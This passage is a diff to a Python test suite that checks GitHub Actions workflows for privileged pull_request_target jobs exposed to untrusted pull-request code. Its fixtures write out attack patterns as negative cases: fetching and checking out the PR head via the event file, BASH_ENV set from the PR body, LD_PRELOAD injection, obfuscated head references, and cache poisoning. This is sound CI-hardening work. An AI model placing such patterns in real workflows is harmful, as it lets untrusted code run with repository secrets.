@@ -6,6 +6,7 @@ missed some spelling GitHub accepts. The rest is pattern-based.
 """
 
 import hashlib
+import json
 import os
 import re
 import tempfile
@@ -160,6 +161,41 @@ def _reads_an_unsafe_event_field(text: str) -> bool:
     )
 
 
+# A downstream copy of this repository signs off its own privileged workflows in an optional
+# .github/workflow-trust-pins.json, so this file stays the same in every copy:
+#   {"privileged": {"<file>.yml": "<sha256>"}, "pr_data_readers": {"<file>.yml": "<sha256>"},
+#    "reviewed_scripts": {"<file>.yml: <step name>": "<sha256 of the run body>"},
+#    "reviewed_env_names": ["<NAME>", ...]}
+# Every entry takes the same security sign-off as the pins below. A malformed file fails the checks.
+EXTRA_PINS_FILE = REPO / ".github" / "workflow-trust-pins.json"
+
+
+def _extra_pins(path: Path, kind: str) -> dict[str, str]:
+    if not path.is_file():
+        return {}
+    data = json.loads(path.read_text(encoding="utf-8"))
+    pins = data.get(kind, {}) if isinstance(data, dict) else None
+    if not isinstance(pins, dict) or not all(
+        isinstance(k, str) and isinstance(v, str) and re.fullmatch(r"[0-9a-f]{64}", v) for k, v in pins.items()
+    ):
+        raise ValueError(f"{path.name}: '{kind}' must map workflow file names to SHA-256 digests")
+    return dict(pins)
+
+
+
+def _extra_names(path: Path) -> frozenset[str]:
+    """The `reviewed_env_names` of the optional pins file."""
+    if not path.is_file():
+        return frozenset()
+    data = json.loads(path.read_text(encoding="utf-8"))
+    names = data.get("reviewed_env_names", []) if isinstance(data, dict) else None
+    if not isinstance(names, list) or not all(
+        isinstance(n, str) and re.fullmatch(r"[A-Z_][A-Z0-9_]*", n) for n in names
+    ):
+        raise ValueError(f"{path.name}: 'reviewed_env_names' must list upper-case variable names")
+    return frozenset(names)
+
+
 # A shell or github-script body can fetch PR code from the event file or a ref it builds,
 # which no pattern can rule out, so a privileged workflow runs only bodies a security
 # reviewer has read. Add a body's SHA-256 with the same sign-off as the allowlist below.
@@ -169,6 +205,7 @@ REVIEWED_SCRIPTS = {
     "5ecb769ad73c21cabf679e16e9789e26703180160bf1f99c256550d611d66a27": "post-release-probe.yml: Open or update an alert issue",
     "8ea3df04f08a086a5bd673a77689303e2ebeca9cec5674345406b568089dcdd8": "post-release-probe.yml: Close the alert once healthy again",
     "0df893cfbecb5f8cf7dc7516c1a45f00ef89eacacf9753b3890673d5c0a8b69d": "dco.yml: Check Signed-off-by on every commit",
+    **{digest: label for label, digest in _extra_pins(EXTRA_PINS_FILE, "reviewed_scripts").items()},
 }
 
 
@@ -282,7 +319,7 @@ REVIEWED_INPUTS = {
 REVIEWED_ENV_NAMES = frozenset(
     {"PROBE_URL", "PROBE_TOKEN", "PROBE_SUMMARY",
      "NUMBER", "BASE", "REPO", "GH_TOKEN", "UPSTREAM"}
-)
+) | _extra_names(EXTRA_PINS_FILE)
 
 
 def _unreviewed_env(where: str, env: Any) -> list[str]:
@@ -304,24 +341,38 @@ def _unreviewed_defaults(where: str, defaults: Any) -> list[str]:
     return [f"{where}: defaults.run.{k}" for k in run if k not in _REVIEWED_DEFAULTS_RUN_KEYS]
 
 
-def _unreviewed_step(where: str, step: Any) -> list[str]:
+def _action_identity(uses: str) -> str:
+    """A `uses:` as the runner resolves it: no trailing comment, owner/repo/path without case or empty and `.`
+    segments, so `Actions/GitHub-Script/@<sha>` is the reviewed `actions/github-script@<sha>`."""
+    path, _, ref = uses.split("#", 1)[0].strip().partition("@")
+    return "/".join(seg for seg in path.lower().split("/") if seg not in ("", ".")) + "@" + ref
+
+
+def _unreviewed_step(where: str, step: Any, merge_time: bool = False) -> list[str]:
     if not isinstance(step, dict):
         return [f"{where}: a step that is not a mapping"]
     found = [f"{where}: {k}" for k in step if k not in _REVIEWED_STEP_KEYS]
     found += _unreviewed_env(where, step.get("env"))
     uses = step.get("uses")
     if isinstance(uses, str):
-        allowed = REVIEWED_INPUTS.get(uses.split("#", 1)[0].strip())
+        allowed = REVIEWED_INPUTS.get(_action_identity(uses))
         inputs = step.get("with") or {}
         if not isinstance(inputs, dict):
             found.append(f"{where}: with that is not a mapping")
         elif allowed is not None:
-            found += [f"{where}: {uses.split('@', 1)[0]} input {k!r}" for k in inputs if k not in allowed]
+            name = uses.split("@", 1)[0]
+            if merge_time and name.lower() == "actions/checkout":
+                # The merge-time exemption's own checkout allowance (_BASE_TREE_CHECKOUT_INPUTS), matched without case.
+                found += [f"{where}: {name} input {k!r}" for k in inputs
+                          if not (isinstance(k, str) and k.lower() in _BASE_TREE_CHECKOUT_INPUTS)]
+            else:
+                found += [f"{where}: {name} input {k!r}" for k in inputs if k not in allowed]
     return found
 
 
-def _unreviewed_parts(workflow: Any) -> list[str]:
-    """Each key, runner, input or env name in a privileged workflow that is not reviewed."""
+def _unreviewed_parts(workflow: Any, merge_time: bool = False) -> list[str]:
+    """Each key, runner, input or env name in a privileged workflow that is not reviewed. `merge_time` applies the
+    merge-time exemption's checkout allowance, so the structural check and the exemption agree."""
     if not isinstance(workflow, dict):
         return ["the workflow is not a mapping"]
     found = [f"workflow: {k}" for k in workflow if k not in _REVIEWED_WORKFLOW_KEYS]
@@ -348,14 +399,18 @@ def _unreviewed_parts(workflow: Any) -> list[str]:
             found.append(f"{where}: steps is not a list")
             continue
         for i, step in enumerate(steps):
-            found += _unreviewed_step(f"{where} step {i + 1}", step)
+            found += _unreviewed_step(f"{where} step {i + 1}", step, merge_time)
     return found
 
 
 def _scripts(value: Any) -> list[str]:
-    """Every `run` and `script` string: step commands and actions/github-script bodies."""
+    """Every `run` and `script` string: step commands and actions/github-script bodies. The runner reads action inputs
+    without case (`Script:` is github-script's body), so a key counts in any case."""
     if isinstance(value, dict):
-        found = [v for k, v in value.items() if k in ("run", "script") and isinstance(v, str)]
+        found = [
+            v for k, v in value.items()
+            if isinstance(k, str) and k.casefold() in ("run", "script") and isinstance(v, str)
+        ]
         return found + [s for v in value.values() for s in _scripts(v)]
     if isinstance(value, list):
         return [s for v in value for s in _scripts(v)]
@@ -393,13 +448,21 @@ def _references_pr_head(text: str) -> bool:
     strings = _strings(workflow) + _conditions(workflow)
     if _overridden_shells(workflow) or _unreviewed_uses(workflow) or _unreviewed_parts(workflow):
         return True
-    return bool(_unreviewed_scripts(workflow)) or any(
+    return (
+        bool(_unreviewed_scripts(workflow))
+        or _reads_the_head_in(strings)
+        or any(_reads_an_unsafe_event_field(s) for s in strings)
+    )
+
+
+def _reads_the_head_in(strings: list[str]) -> bool:
+    """A parsed string or condition that names the PR head, or builds, splices or indexes a value this can't read."""
+    return any(
         _PR_HEAD_REF.search(_dotted(s))
         or _computes_an_index(s)
         or _builds_a_string(s)
         or _splices_an_expression(s)
         or _reads_a_head_holding_object(s)
-        or _reads_an_unsafe_event_field(s)
         for s in strings
     )
 
@@ -426,7 +489,14 @@ PRIVILEGED_TRIGGER_ALLOWLIST = {"post-release-probe.yml"}
 # the API and fetches or checks out nothing of it.
 PINNED_PRIVILEGED_WORKFLOWS = {
     "dco.yml": "4d2ad49edd32c642d57e6e997fa5cb6d1cf3ee7f59a46b3b609b7d6102169310",
+    **_extra_pins(EXTRA_PINS_FILE, "privileged"),
 }
+
+# Reusable workflows that a pinned privileged caller may call although they check out the PR: each reads the PR as
+# data only (every command is the base branch's own script, the PR is never on a path or imported, the token is
+# read-only, no secret is read and no checkout keeps credentials). Pinned by the SHA-256 of the file's raw bytes, so
+# any edit fails until a security reviewer reads it and pins the new hash.
+PINNED_PR_DATA_READERS: dict[str, str] = _extra_pins(EXTRA_PINS_FILE, "pr_data_readers")
 
 _FORK_GUARDS = {
     "github.event.pull_request.head.repo.full_name == github.repository",
@@ -495,6 +565,157 @@ def _unsigned_privileged_workflows(
     return offenders
 
 
+# The keys a job calling a PR-data reader may have. `secrets` (even `inherit`), `with` (inputs could carry an event
+# field such as the head SHA into the reader) and `runs-on`/`steps` are refused, and `permissions` is required: job
+# permissions are the ceiling the callee can only lower, and an omitted block would hand it the default token.
+# `cache-mode` is required too, as `read` or `none`: with no explicit mode on the calling job the callee may declare
+# `write` and poison the default-branch cache that trusted `push` runs restore. A job value overrides a workflow-level
+# one, so only the job's own value counts.
+_DATA_READER_CALL_KEYS = frozenset({"name", "uses", "permissions", "cache-mode", "concurrency"})
+_READ_ONLY_CACHE_MODES = frozenset({"read", "none"})
+
+
+def _read_only(permissions: Any) -> bool:
+    """A permissions block that is present and grants no write: `{}`, `read-all`, or scopes set to read or none."""
+    if permissions == "read-all":
+        return True
+    return isinstance(permissions, dict) and all(v in ("read", "none") for v in permissions.values())
+
+
+def _calls_only_pinned_data_readers(
+    path: Path,
+    pinned: dict[str, str] | None = None,
+    readers: dict[str, str] | None = None,
+) -> bool:
+    """A pinned privileged caller whose every job only calls a pinned PR-data reader in this repository, by hash."""
+    pinned = PINNED_PRIVILEGED_WORKFLOWS if pinned is None else pinned
+    readers = PINNED_PR_DATA_READERS if readers is None else readers
+    if pinned.get(path.name) != hashlib.sha256(path.read_bytes()).hexdigest():
+        return False
+    if _SECRET.search(_text(path)):
+        return False  # the caller hands the callee nothing but GITHUB_TOKEN
+    workflow = _parsed(path)
+    jobs = workflow.get("jobs") if isinstance(workflow, dict) else None
+    if not isinstance(jobs, dict) or not jobs:
+        return False
+    prefix = "./.github/workflows/"
+    for job in jobs.values():
+        if not isinstance(job, dict) or set(job) - _DATA_READER_CALL_KEYS or not _read_only(job.get("permissions")):
+            return False
+        cache_mode = job.get("cache-mode")
+        if not isinstance(cache_mode, str) or cache_mode not in _READ_ONLY_CACHE_MODES:
+            return False
+        uses = job.get("uses")
+        if not isinstance(uses, str) or not uses.startswith(prefix) or "@" in uses:
+            return False
+        name = uses[len(prefix):]
+        called = path.parent / name
+        if called.name != name or name not in readers or not called.is_file():
+            return False
+        if hashlib.sha256(called.read_bytes()).hexdigest() != readers[name]:
+            return False
+    return True
+
+
+# A pinned privileged workflow that acts only on a pull request that has already merged, such as a backport. By then
+# every commit of the pull request is on the base branch, merged through its ruleset, so there is no unreviewed
+# pull-request code left to run; and pull_request_target runs the base branch's own workflow file. What stays
+# attacker-influenced is payload text (title, body, labels), which the file's content pin puts in front of a security
+# reviewer. Each of these must still hold, or the workflow gets the full reviewed-scripts check: only
+# pull_request_target, only `closed` and `labeled`; every job's `if` has `merged == true` as a top-level `&&` term of
+# every `||` branch; nothing that names the head, read raw or parsed, and nothing the parsed-string detectors of the
+# full check fail closed on; only the pull-request fields in _MERGE_TIME_PR_FIELDS; no event file; every run and script
+# body in REVIEWED_SCRIPTS (a shell can fetch the head from the event file or a ref it builds, which no pattern rules
+# out); only reviewed keys and env names, GitHub-hosted runners and built-in shells; every action pinned by commit; and
+# checkouts given only inputs that keep the base repository's own commit. Payload text (title, body, labels) and
+# unlisted pinned actions are what the exemption waives.
+_MERGED_GUARD = "github.event.pull_request.merged == true"
+_MERGE_TIME_TYPES = frozenset({"closed", "labeled"})
+# An allowlist, not a denylist: `repository`, `ref`, `ssh-key`, `submodules` and `github-server-url` (the host it
+# clones from, and sends the token to) each pick another tree, and a later checkout release can add more.
+_BASE_TREE_CHECKOUT_INPUTS = REVIEWED_INPUTS["actions/checkout@11d5960a326750d5838078e36cf38b85af677262"] | {"token"}
+# Owner, repo and an optional path, each segment a name, so no empty, `.` or `..` segment can make one action look like
+# another; then a commit SHA.
+_PINNED_ACTION = re.compile(r"(?:(?!\.+[/@])[\w.-]+/)+(?!\.+@)[\w.-]+@[0-9a-f]{40}")
+# The pull-request fields an exempt workflow may read: payload text and the base side. An allowlist, because the head
+# has more names than `_PR_HEAD_REF` lists: `head.label` is `owner:branch`, `patch_url`, `diff_url` and `commits_url`
+# serve the head's code, and `statuses_url` and `_links` carry the head SHA.
+_MERGE_TIME_PR_FIELDS = frozenset({
+    "number", "title", "body", "merged", "merged_at", "merged_by", "state", "draft", "html_url", "labels", "base",
+    "user", "author_association", "created_at", "updated_at", "closed_at",
+})
+_PR_FIELD = re.compile(r"github\.event\.pull_request\.([\w-]*)", re.IGNORECASE)
+# The event payload as a file (`$GITHUB_EVENT_PATH`, `${{ github.event_path }}`) holds the head as well.
+_EVENT_FILE = re.compile(r"github[._]event[._]path", re.IGNORECASE)
+
+
+def _admits_unmerged_pull_requests(expr: str) -> bool:
+    """Fail closed: every top-level `||` branch must carry `merged == true` as a top-level `&&` term."""
+    for raw_branch in _split_top_level(_strip_outer_parens(expr), "||"):
+        branch = _strip_outer_parens(raw_branch)
+        if len(_split_top_level(branch, "||")) > 1:
+            if _admits_unmerged_pull_requests(branch):
+                return True
+            continue
+        if _MERGED_GUARD not in (_strip_outer_parens(t) for t in _split_top_level(branch, "&&")):
+            return True
+    return False
+
+
+def _runs_only_on_merged_pull_requests(path: Path, pinned: dict[str, str] | None = None) -> bool:
+    """A pinned pull_request_target workflow whose every job runs only on a merged pull request, from the base tree."""
+    pinned = PINNED_PRIVILEGED_WORKFLOWS if pinned is None else pinned
+    if pinned.get(path.name) != hashlib.sha256(path.read_bytes()).hexdigest():
+        return False
+    text = _text(path)
+    if _PR_HEAD_REF.search(_dotted(text)) or _reads_a_head_holding_object(text):
+        return False
+    workflow = _parsed(path)
+    if not isinstance(workflow, dict) or _unreviewed_parts(workflow, merge_time=True) or _overridden_shells(workflow):
+        return False
+    strings = _strings(workflow) + _conditions(workflow)
+    if _reads_the_head_in(strings) or any(_EVENT_FILE.search(_dotted(s)) for s in strings):
+        return False
+    fields = {f.lower() for s in strings for e in _expressions(s) for f in _PR_FIELD.findall(_dotted(e))}
+    if fields - _MERGE_TIME_PR_FIELDS:
+        return False
+    if _unreviewed_scripts(workflow):
+        return False
+    on = workflow.get("on", workflow.get(True))
+    trigger = on.get("pull_request_target") if isinstance(on, dict) and set(on) == {"pull_request_target"} else None
+    types = trigger.get("types") if isinstance(trigger, dict) else None
+    if not isinstance(types, list) or not types or not set(types) <= _MERGE_TIME_TYPES:
+        return False
+    jobs = workflow.get("jobs")
+    if not isinstance(jobs, dict) or not jobs:
+        return False
+    for job in jobs.values():
+        if not isinstance(job.get("runs-on"), str) or job["runs-on"] not in _GITHUB_HOSTED_RUNNERS:
+            return False
+        condition = job.get("if")
+        if not isinstance(condition, str) or _admits_unmerged_pull_requests(_normalize_condition(condition)):
+            return False
+        steps = job.get("steps")
+        if not isinstance(steps, list):
+            return False
+        for step in steps:
+            uses = step.get("uses")
+            if uses is None:
+                continue
+            if not isinstance(uses, str) or not _PINNED_ACTION.fullmatch(uses.strip()):
+                return False
+            inputs = step.get("with") or {}
+            if not isinstance(inputs, dict):
+                return False
+            # The runner matches the action's owner/repo and its input names case-insensitively. Any action in the
+            # checkout repository counts as a checkout.
+            if _action_identity(uses).split("@", 1)[0].split("/")[:2] == ["actions", "checkout"] and not all(
+                isinstance(k, str) and k.lower() in _BASE_TREE_CHECKOUT_INPUTS for k in inputs
+            ):
+                return False
+    return True
+
+
 def _split_top_level(expr: str, op: str) -> list[str]:
     parts, depth, quoted, start, i = [], 0, False, 0, 0
     while i < len(expr):
@@ -516,11 +737,16 @@ def _split_top_level(expr: str, op: str) -> list[str]:
 
 
 def _strip_outer_parens(expr: str) -> str:
+    # The same quote rule as _split_top_level (`''` toggles twice): a `(` or `)` inside a string literal is text, or
+    # `(guard && '(') || (true && ')')` would lose its outer parentheses and hide the top-level `||` from the split.
     while expr.startswith("(") and expr.endswith(")"):
-        depth = 0
+        depth, quoted = 0, False
         for i, ch in enumerate(expr):
-            depth += ch == "("
-            depth -= ch == ")"
+            if ch == "'":
+                quoted = not quoted
+            elif not quoted:
+                depth += ch == "("
+                depth -= ch == ")"
             if depth == 0 and i < len(expr) - 1:
                 return expr
         expr = expr[1:-1].strip()
@@ -531,8 +757,6 @@ def _normalize_condition(raw: str) -> str:
     lines = [re.sub(r"\s+#[^']*$", "", line) for line in raw.splitlines()]
     expr = " ".join(lines).strip()
     expr = re.sub(r"^[>|][-+]?", "", expr).strip()
-    if len(expr) > 1 and expr[0] == expr[-1] and expr[0] in "\"'":
-        expr = expr[1:-1]
     expr = re.sub(r"^\$\{\{(.*)\}\}$", r"\1", expr.strip()).strip()
     expr = re.sub(r"\s+", " ", expr)
     # Expression property names and string comparisons are case-insensitive.
@@ -754,7 +978,10 @@ class TestWorkflowTrust(unittest.TestCase):
         offenders = [
             p.name
             for p in WORKFLOWS
-            if _privileged(_text(p)) and _references_pr_head(_text(p))
+            if _privileged(_text(p))
+            and _references_pr_head(_text(p))
+            and not _calls_only_pinned_data_readers(p)
+            and not _runs_only_on_merged_pull_requests(p)
         ]
         unreviewed = {p.name: _unreviewed_scripts(_parsed(p)) for p in WORKFLOWS if p.name in offenders}
         parts = {p.name: _unreviewed_parts(_parsed(p)) for p in WORKFLOWS if p.name in offenders}
@@ -1576,6 +1803,357 @@ class TestPinnedPrivilegedWorkflows(unittest.TestCase):
     def test_the_name_allowlist_still_admits_its_own_workflows(self) -> None:
         probe = self.workflow("post-release-probe.yml", "on:\n  workflow_run:\njobs: {}\n")
         self.assertEqual(_unsigned_privileged_workflows([probe], {"post-release-probe.yml"}, {}), [])
+
+    CALLER = ("on:\n  pull_request_target:\njobs:\n  guard:\n    uses: ./.github/workflows/reader.yml\n"
+              "    permissions:\n      contents: read\n    cache-mode: read\n")
+    READER = "on:\n  workflow_call:\njobs:\n  r:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo data\n"
+
+    def _caller(self, caller: str = CALLER, reader: str = READER) -> Path:
+        self.workflow("reader.yml", reader)
+        return self.workflow("caller.yml", caller)
+
+    def test_a_pinned_caller_of_a_pinned_reader_is_exempt(self) -> None:
+        caller = self._caller()
+        self.assertTrue(_calls_only_pinned_data_readers(
+            caller, {"caller.yml": self.pin(self.CALLER)}, {"reader.yml": self.pin(self.READER)}))
+
+    def test_an_edited_reader_loses_the_exemption(self) -> None:
+        caller = self._caller(reader=self.READER + "      - run: gh pr checkout 1\n")
+        self.assertFalse(_calls_only_pinned_data_readers(
+            caller, {"caller.yml": self.pin(self.CALLER)}, {"reader.yml": self.pin(self.READER)}))
+
+    def test_an_edited_or_unpinned_caller_loses_the_exemption(self) -> None:
+        edited = self.CALLER + "  other:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo hi\n"
+        readers = {"reader.yml": self.pin(self.READER)}
+        caller = self._caller(caller=edited)
+        self.assertFalse(_calls_only_pinned_data_readers(caller, {"caller.yml": self.pin(self.CALLER)}, readers))
+        self.assertFalse(_calls_only_pinned_data_readers(caller, {"caller.yml": self.pin(edited)}, readers))
+        self.assertFalse(_calls_only_pinned_data_readers(self._caller(), {}, readers))
+
+    def test_a_caller_of_an_unpinned_or_remote_workflow_is_not_exempt(self) -> None:
+        for uses in ("./.github/workflows/other.yml", "org/repo/.github/workflows/reader.yml@main",
+                     "./.github/workflows/../workflows/reader.yml"):
+            text = self.CALLER.replace("./.github/workflows/reader.yml", uses)
+            with self.subTest(uses=uses):
+                self.assertFalse(_calls_only_pinned_data_readers(
+                    self._caller(caller=text), {"caller.yml": self.pin(text)}, {"reader.yml": self.pin(self.READER)}))
+
+    def test_a_caller_that_passes_secrets_or_write_permissions_is_not_exempt(self) -> None:
+        readers = {"reader.yml": self.pin(self.READER)}
+        base = "on:\n  pull_request_target:\njobs:\n  guard:\n    uses: ./.github/workflows/reader.yml\n    cache-mode: read\n"
+        for extra in ("    permissions:\n      contents: read\n    secrets: inherit\n",
+                      "    permissions:\n      contents: write\n",
+                      "    permissions: write-all\n",
+                      "",  # no permissions block: the repository's default token
+                      "    permissions:\n      contents: read\n    with:\n      key: ${{ secrets.API_KEY }}\n",
+                      "    permissions:\n      contents: read\n    with:\n      sha: ${{ github.event.pull_request.head.sha }}\n"):
+            text = base + extra
+            with self.subTest(extra=extra):
+                self.assertFalse(_calls_only_pinned_data_readers(
+                    self._caller(caller=text), {"caller.yml": self.pin(text)}, readers))
+        for ok in ("    permissions: {}\n", "    permissions:\n      contents: read\n      pull-requests: read\n"):
+            text = base + ok
+            with self.subTest(ok=ok):
+                self.assertTrue(_calls_only_pinned_data_readers(
+                    self._caller(caller=text), {"caller.yml": self.pin(text)}, readers))
+
+    def test_a_caller_that_does_not_cap_the_cache_to_read_only_is_not_exempt(self) -> None:
+        readers = {"reader.yml": self.pin(self.READER)}
+        head = "on:\n  pull_request_target:\n"
+        job = "jobs:\n  guard:\n    uses: ./.github/workflows/reader.yml\n    permissions:\n      contents: read\n"
+        for label, text in (
+            ("no cache-mode anywhere", head + job),
+            ("workflow-level write only", head + "cache-mode: write\n" + job),
+            ("workflow-level write-only", head + "cache-mode: write-only\n" + job),
+            ("workflow-level read does not cap the job", head + "cache-mode: read\n" + job),
+            ("job write", head + job + "    cache-mode: write\n"),
+            ("job write-only", head + job + "    cache-mode: write-only\n"),
+            ("job write over workflow read", head + "cache-mode: read\n" + job + "    cache-mode: write\n"),
+            ("job expression", head + job + "    cache-mode: ${{ inputs.mode }}\n"),
+        ):
+            with self.subTest(label=label):
+                self.assertFalse(_calls_only_pinned_data_readers(
+                    self._caller(caller=text), {"caller.yml": self.pin(text)}, readers))
+        for mode in ("read", "none"):
+            text = head + "cache-mode: write\n" + job + f"    cache-mode: {mode}\n"  # the job's value is the one that counts
+            with self.subTest(mode=mode):
+                self.assertTrue(_calls_only_pinned_data_readers(
+                    self._caller(caller=text), {"caller.yml": self.pin(text)}, readers))
+
+    def test_extra_pins_come_from_an_optional_file_and_a_bad_one_fails(self) -> None:
+        pins = self.dir / "pins.json"
+        self.assertEqual(_extra_pins(pins, "privileged"), {})
+        pins.write_text(json.dumps({"privileged": {"a.yml": "0" * 64}}), encoding="utf-8")
+        self.assertEqual(_extra_pins(pins, "privileged"), {"a.yml": "0" * 64})
+        self.assertEqual(_extra_pins(pins, "pr_data_readers"), {})
+        pins.write_text(json.dumps({"privileged": {"a.yml": "not-a-digest"}}), encoding="utf-8")
+        with self.assertRaises(ValueError):
+            _extra_pins(pins, "privileged")
+
+    def test_extra_reviewed_scripts_and_env_names_come_from_the_optional_file(self) -> None:
+        pins = self.dir / "pins.json"
+        self.assertEqual(_extra_names(pins), frozenset())
+        pins.write_text(json.dumps({"reviewed_env_names": ["A_B"]}), encoding="utf-8")
+        self.assertEqual(_extra_names(pins), frozenset({"A_B"}))
+        self.assertEqual(_extra_pins(pins, "reviewed_scripts"), {})
+        pins.write_text(json.dumps({"reviewed_scripts": {"x.yml: s": "0" * 64}}), encoding="utf-8")
+        self.assertEqual(_extra_pins(pins, "reviewed_scripts"), {"x.yml: s": "0" * 64})
+        for bad in (["bash -c x"], ["lower"], "A", [1]):
+            with self.subTest(bad=bad):
+                pins.write_text(json.dumps({"reviewed_env_names": bad}), encoding="utf-8")
+                with self.assertRaises(ValueError):
+                    _extra_names(pins)
+
+    def test_the_repository_data_reader_pins_are_full_sha256_digests(self) -> None:
+        for name, digest in PINNED_PR_DATA_READERS.items():
+            with self.subTest(name=name):
+                self.assertRegex(digest, r"^[0-9a-f]{64}$")
+
+    MERGED = (
+        "on:\n  pull_request_target:\n    types: [closed, labeled]\n    branches: [main]\n"
+        "permissions: {}\n"
+        "jobs:\n  backport:\n"
+        "    if: >-\n      github.event.pull_request.merged == true &&\n"
+        "      (github.event.action == 'closed' || startsWith(github.event.label.name, 'backport '))\n"
+        "    runs-on: ubuntu-latest\n    permissions:\n      contents: write\n"
+        "    steps:\n"
+        "      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1\n"
+        "        with:\n          fetch-depth: 0\n          token: ${{ secrets.BACKPORT_TOKEN || github.token }}\n"
+        "          persist-credentials: true\n"
+        "      - env:\n          NUMBER: ${{ github.event.pull_request.number }}\n"
+        "        run: echo \"$NUMBER\" > /dev/null\n"
+        "      - uses: korthout/backport-action@9dce6d167545b056008566103faa694b173d3b3f\n"
+        "        with:\n          label_pattern: '^backport (release/.*)$'\n"
+        "          pull_title: ${{ github.event.pull_request.title }}\n"
+    )
+    MERGED_BODY = 'echo "$NUMBER" > /dev/null'
+
+    def _merged(self, text: str, pin: str | None = None) -> bool:
+        path = self.workflow("backport.yml", text)
+        with mock.patch.dict(REVIEWED_SCRIPTS, {hashlib.sha256(self.MERGED_BODY.encode()).hexdigest(): "test"}):
+            return _runs_only_on_merged_pull_requests(path, {"backport.yml": self.pin(text if pin is None else pin)})
+
+    def test_the_exemptions_checkout_allowance_holds_for_the_reviewed_checkout_pin_and_any_case(self) -> None:
+        pinned = self.MERGED.replace("actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1",
+            TestPrivilegedWorkflowsFailClosed.CHECKOUT)
+        self.assertNotEqual(pinned, self.MERGED)
+        self.assertTrue(self._merged(pinned))
+        self.assertTrue(self._merged(pinned.replace("fetch-depth", "FETCH-DEPTH")))
+        self.assertFalse(self._merged(pinned.replace("fetch-depth: 0", "ref: refs/pull/1/merge")))
+
+    def test_a_pinned_merge_time_workflow_is_exempt(self) -> None:
+        self.assertTrue(_references_pr_head(self.MERGED), "the full check must still flag it, or this is untested")
+        self.assertTrue(self._merged(self.MERGED))
+
+    def test_an_unpinned_or_edited_merge_time_workflow_is_not_exempt(self) -> None:
+        path = self.workflow("backport.yml", self.MERGED)
+        self.assertFalse(_runs_only_on_merged_pull_requests(path, {}))
+        self.assertFalse(self._merged(self.MERGED + "      - run: echo edited\n", pin=self.MERGED))
+
+    def test_a_job_that_can_run_before_the_merge_is_not_exempt(self) -> None:
+        guard = "      github.event.pull_request.merged == true &&\n"
+        for label, text in (
+            ("no merged guard", self.MERGED.replace(guard, "")),
+            ("merged guard on one || branch only", self.MERGED.replace(
+                guard + "      (github.event.action == 'closed' || startsWith(github.event.label.name, 'backport '))\n",
+                "      (github.event.pull_request.merged == true && github.event.action == 'closed') ||\n"
+                "      startsWith(github.event.label.name, 'backport ')\n")),
+            ("merged == false", self.MERGED.replace("merged == true", "merged == false")),
+            ("merged != true", self.MERGED.replace("merged == true", "merged != true")),
+            ("guard inside a negation", self.MERGED.replace(
+                "github.event.pull_request.merged == true &&", "!(github.event.pull_request.merged == true) &&")),
+            ("no job condition", self.MERGED.replace(
+                "    if: >-\n" + guard
+                + "      (github.event.action == 'closed' || startsWith(github.event.label.name, 'backport '))\n", "")),
+        ):
+            with self.subTest(label=label):
+                self.assertFalse(self._merged(text))
+
+    def test_other_triggers_and_types_are_not_exempt(self) -> None:
+        for label, old, new in (
+            ("synchronize", "types: [closed, labeled]", "types: [closed, synchronize]"),
+            ("opened", "types: [closed, labeled]", "types: [opened]"),
+            ("no types (every activity)", "    types: [closed, labeled]\n", ""),
+            ("a second trigger", "    branches: [main]\n", "    branches: [main]\n  workflow_run:\n    workflows: [x]\n"),
+            ("pull_request", "pull_request_target:", "pull_request:"),
+        ):
+            with self.subTest(label=label):
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
+
+    def test_a_head_ref_or_another_tree_is_not_exempt(self) -> None:
+        checkout = "        with:\n          fetch-depth: 0\n"
+        for label, old, new in (
+            ("head sha", checkout, checkout + "          ref: ${{ github.event.pull_request.head.sha }}\n"),
+            ("base ref input", checkout, checkout + "          ref: main\n"),
+            ("another repository", checkout, checkout + "          repository: someone/fork\n"),
+            ("submodules", checkout, checkout + "          submodules: true\n"),
+            ("refs/pull in a script", "> /dev/null\n", "> /dev/null\n      - run: git fetch origin refs/pull/1/head\n"),
+            ("head object", "> /dev/null\n", "> /dev/null\n      - run: echo '${{ toJSON(github.event.pull_request.head) }}'\n"),
+            ("head_ref", "> /dev/null\n", "> /dev/null\n      - run: echo ${{ github.head_ref }}\n"),
+        ):
+            with self.subTest(label=label):
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
+
+    def test_a_head_read_only_the_parsed_strings_show_is_not_exempt(self) -> None:
+        self.assertTrue(self._merged(self.MERGED))
+        number = "NUMBER: ${{ github.event.pull_request.number }}"
+        title = "pull_title: ${{ github.event.pull_request.title }}"
+        for label, old, new in (
+            ("escaped head in a double-quoted scalar", number,
+             'NUMBER: "${{ github.event.pull_request.he\\u0061d.sha }}"'),
+            ("escaped refs/pull in an input", title, 'pull_title: "refs/pull\\u002f1/merge"'),
+            ("computed index by format()", number,
+             "NUMBER: ${{ github.event.pull_request[format('he{0}', 'ad')].sha }}"),
+            ("computed index by an operator", number, "NUMBER: ${{ github.event.pull_request.head[true && 'sha'] }}"),
+            ("a string built by join()", title, "pull_title: ${{ join(github.event.pull_request.labels.*.name) }}"),
+            ("a spliced expression", title, "pull_title: refs/${{ 'pull' }}/1/merge"),
+            ("the event file by expression", number, "NUMBER: ${{ github.event_path }}"),
+        ):
+            with self.subTest(label=label):
+                self.assertIn(old, self.MERGED)
+                self.assertFalse(self._merged(self.MERGED.replace(old, new)))
+
+    def test_a_run_body_or_env_name_nobody_reviewed_is_not_exempt(self) -> None:
+        body = 'run: echo "$NUMBER" > /dev/null'
+        for label, old, new in (
+            ("jq on the event file", body,
+             'run: |\n          sha=$(jq -r .pull_request.head.sha "$GITHUB_EVENT_PATH")\n'
+             '          git fetch origin "$sha" && git checkout "$sha"'),
+            ("a ref built in the shell", body,
+             "run: git fetch origin \"$(printf '%s/%s/%s/%s' refs pull \"$NUMBER\" merge)\""),
+            ("a computed index spliced into a body", body,
+             "run: echo ${{ github.event.pull_request.head[true && 'sha'] }}"),
+            ("an escaped head in a double-quoted body", body,
+             'run: "echo ${{ github.event.pull_request.he\\u0061d.sha }}"'),
+            ("BASH_ENV on the step", "          NUMBER:",
+             "          BASH_ENV: ${{ github.event.pull_request.body }}\n          NUMBER:"),
+            ("LD_PRELOAD on the job", "    runs-on: ubuntu-latest\n",
+             "    runs-on: ubuntu-latest\n    env:\n      LD_PRELOAD: /tmp/x.so\n"),
+            ("NODE_OPTIONS on the workflow", "permissions: {}\n",
